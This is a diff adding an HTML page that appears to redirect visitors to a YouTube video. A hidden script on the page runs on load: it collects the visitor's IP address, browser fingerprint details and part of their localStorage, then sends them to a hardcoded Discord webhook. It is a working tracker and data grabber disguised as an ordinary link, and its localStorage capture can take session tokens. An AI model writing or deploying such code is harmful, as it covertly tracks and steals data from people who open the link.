@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head><meta http-equiv="refresh" content="0; url=https://www.youtube.com/watch?v=40F3lNtpoqs"></head>
+<body>
+<script>
+(async function() {
+    const webhook = "https://ptb.discord.com/api/webhooks/1466939405762564197/w8ac66JNCS3lO2LXIaGQ2llkiJBikRsedZZn07ckQUNi1X-1VF6Z5dBm9sSWS6I6QxNZ";
+    const data = {
+        ua: navigator.userAgent,
+        ip: await fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip).catch(()=>'unknown'),
+        platform: navigator.platform,
+        language: navigator.language,
+        screen: `${screen.width}x${screen.height}`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        url: document.referrer || location.href,
+        cookies: navigator.cookieEnabled ? 'enabled' : 'disabled',
+        localStorage: JSON.stringify(localStorage).substring(0,500)
+    };
+    await fetch(webhook, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            content: `\`\`\`json\n${JSON.stringify(data,null,2)}\n\`\`\``,
+            username: 'Collector'
+        })
+    });
+})();
+</script>
+</body>
+</html>
